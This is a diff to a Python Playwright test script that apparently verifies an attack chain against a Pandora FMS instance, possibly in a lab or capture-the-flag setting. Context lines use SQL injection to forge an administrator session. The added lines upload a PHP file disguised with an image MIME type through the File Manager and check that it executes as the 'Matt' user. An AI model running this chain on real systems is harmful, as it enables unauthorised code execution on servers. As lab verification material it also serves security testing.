@@ -61,6 +61,22 @@ def main() -> None:
         assert sqli_response is not None and sqli_response.status == 200, 'SQLi session forgery did not return HTTP 200'
         forged_page.goto(BASE + '/index.php?sec=gsetup&sec2=godmode/setup/file_manager', wait_until='domcontentloaded')
         assert 'Upload Files' in forged_page.locator('body').inner_text(), 'forged administrator session cannot access File Manager'
+
+        print('CHECK: original File Manager uploads a PHP file that executes as Matt')
+        upload_form = forged_page.locator('form').filter(
+            has=forged_page.locator('input[name="upload_file_or_zip"][value="1"]')
+        ).first
+        assert upload_form.count() == 1, 'original File Manager upload form missing'
+        upload_form.locator('input[type="file"][name="file"]').set_input_files({
+            'name': 'ttp-pandora-browser-check.php',
+            'mimeType': 'image/png',
+            'buffer': b"<?php echo 'FILEMANAGER-PHP-EXECUTED:' . (function_exists('posix_geteuid') ? posix_geteuid() : getmyuid()); ?>",
+        })
+        upload_form.evaluate('(form) => form.submit()')
+        forged_page.wait_for_load_state('domcontentloaded')
+        upload_response = forged_page.goto(BASE + '/images/ttp-pandora-browser-check.php', wait_until='domcontentloaded')
+        assert upload_response is not None and upload_response.status == 200, 'uploaded PHP file is not reachable'
+        assert 'FILEMANAGER-PHP-EXECUTED:1000' in forged_page.locator('body').inner_text(), 'File Manager PHP did not execute in the Matt context'
         forged_context.close()
 
         page.goto(BASE + '/index.php?sec=estado&sec2=operation/agentes/estado_agente', wait_until='domcontentloaded')
